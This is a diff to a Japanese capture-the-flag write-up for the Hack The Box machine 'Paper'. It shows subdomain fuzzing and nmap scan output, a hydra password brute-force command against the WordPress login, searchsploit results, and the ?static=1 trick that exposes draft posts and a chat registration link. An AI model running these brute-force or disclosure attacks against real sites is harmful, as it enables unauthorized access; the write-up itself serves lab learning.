@@ -85,6 +85,51 @@ X-Backend-Serverにoffice.paperというドメインがあることがわかっ�
 $ sudo wfuzz -w subdomains-top1million-110000.txt -c -f wfuzz-output.txt -u "paper.htb" -H "HOST:FUZZ.paper.htb" --hc 301                                                                                                                    1
 ```
 
+office.paperに対してポートスキャンを行うと
+WordPress 5.2.3が動いている
+```
+┌──(kali㉿kali)-[~/share/ctf/htb/paper]
+└─$ nmap -sV -sC -Pn office.paper -oN nmap2.txt     
+Host discovery disabled (-Pn). All addresses will be marked 'up' and scan times will be slower.
+Starting Nmap 7.91 ( https://nmap.org ) at 2022-05-21 02:13 EDT
+Nmap scan report for office.paper (10.10.11.143)
+Host is up (0.20s latency).
+rDNS record for 10.10.11.143: paper.htb
+Not shown: 989 closed ports
+PORT      STATE    SERVICE    VERSION
+22/tcp    open     ssh        OpenSSH 8.0 (protocol 2.0)
+| ssh-hostkey: 
+|   2048 10:05:ea:50:56:a6:00:cb:1c:9c:93:df:5f:83:e0:64 (RSA)
+|   256 58:8c:82:1c:c6:63:2a:83:87:5c:2f:2b:4f:4d:c3:79 (ECDSA)
+|_  256 31:78:af:d1:3b:c4:2e:9d:60:4e:eb:5d:03:ec:a0:22 (ED25519)
+80/tcp    open     http       Apache httpd 2.4.37 ((centos) OpenSSL/1.1.1k mod_fcgid/2.3.9)
+|_http-generator: WordPress 5.2.3
+|_http-server-header: Apache/2.4.37 (centos) OpenSSL/1.1.1k mod_fcgid/2.3.9
+|_http-title: Blunder Tiffin Inc. &#8211; The best paper company in the elec...
+443/tcp   open     ssl/ssl    Apache httpd (SSL-only mode)
+|_http-generator: HTML Tidy for HTML5 for Linux version 5.7.28
+| http-methods: 
+|_  Potentially risky methods: TRACE
+|_http-server-header: Apache/2.4.37 (centos) OpenSSL/1.1.1k mod_fcgid/2.3.9
+|_http-title: HTTP Server Test Page powered by CentOS
+| ssl-cert: Subject: commonName=localhost.localdomain/organizationName=Unspecified/countryName=US
+| Subject Alternative Name: DNS:localhost.localdomain
+| Not valid before: 2021-07-03T08:52:34
+|_Not valid after:  2022-07-08T10:32:34
+|_ssl-date: TLS randomness does not represent time
+| tls-alpn: 
+|_  http/1.1
+1066/tcp  filtered fpo-fns
+1145/tcp  filtered x9-icue
+3945/tcp  filtered emcads
+4001/tcp  filtered newoak
+5051/tcp  filtered ida-agent
+10082/tcp filtered amandaidx
+10566/tcp filtered unknown
+20222/tcp filtered ipulse-ics
+```
+
+
 ## Access
 
 
@@ -98,6 +143,55 @@ http://office.paper/
 http://office.paper/wp-login.php
 最下段にログインできるリンクあり。
 ワードプレスの模様。
+
+#hydra でパスワードを総当りしてみるも、時間がかかりすぎるので断念。
+```
+hydra -l prisonmike -L ~/SecLists/Passwords/Common-Credentials/10-million-password-list-top-1000000.txt  office.paper  http-post-form "/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log+In&redirect_to=http%3A%2F%2Foffice.paper%2Fwp-admin%2F&testcookie=1:F=The password you entered for the username" -V
+```
+
+wordpressの脆弱性を突いてみる。
+```
+┌──(kali㉿kali)-[~/share/ctf/htb/paper]
+└─$ searchsploit Wordpress 5.2.3                    
+---------------------------------------------------------------------------- ---------------------------------
+ Exploit Title                                                              |  Path
+---------------------------------------------------------------------------- ---------------------------------
+WordPress Core 5.2.3 - Cross-Site Host Modification                         | php/webapps/47361.pl
+WordPress Core < 5.2.3 - Viewing Unauthenticated/Password/Private Posts     | multiple/webapps/47690.md
+WordPress Core < 5.3.x - 'xmlrpc.php' Denial of Service                     | php/dos/47800.py
+WordPress Plugin DZS Videogallery < 8.60 - Multiple Vulnerabilities         | php/webapps/39553.txt
+WordPress Plugin iThemes Security < 7.0.3 - SQL Injection                   | php/webapps/44943.txt
+WordPress Plugin Rest Google Maps < 7.11.18 - SQL Injection                 | php/webapps/48918.sh
+---------------------------------------------------------------------------- ---------------------------------
+Shellcodes: No Results
+```
+
+/usr/share/exploitdb/exploits/multiple/webapps/47690.mdの説明を見る。
+```
+┌──(kali㉿kali)-[~/share/ctf/htb/paper]
+└─$ cat /usr/share/exploitdb/exploits/multiple/webapps/47690.md                                     126 ⨯ 2 ⚙
+So far we know that adding `?static=1` to a wordpress URL should leak its secret content
+
+Here are a few ways to manipulate the returned entries:
+
+- `order` with `asc` or `desc`
+- `orderby`
+- `m` with `m=YYYY`, `m=YYYYMM` or `m=YYYYMMDD` date format
+
+
+In this case, simply reversing the order of the returned elements suffices and `http://wordpress.local/?static=1&order=asc` will show the secret content:                                                                                                              
+```
+
+ 下記にアクセスすることで、下書き状態の記事にアクセスできる。
+ http://office.paper/?static=1&order=desc
+
+下書きの中に下記でアカウントを作れるみたい。
+http://chat.office.paper/register/8qozr226AhkCHZdyY
+
+/etc/hostsにchat.office.paperを追加する。
+
+rocket chatにつながる
+http://chat.office.paper/home
 
 ### FTPに繋いでみる。
 
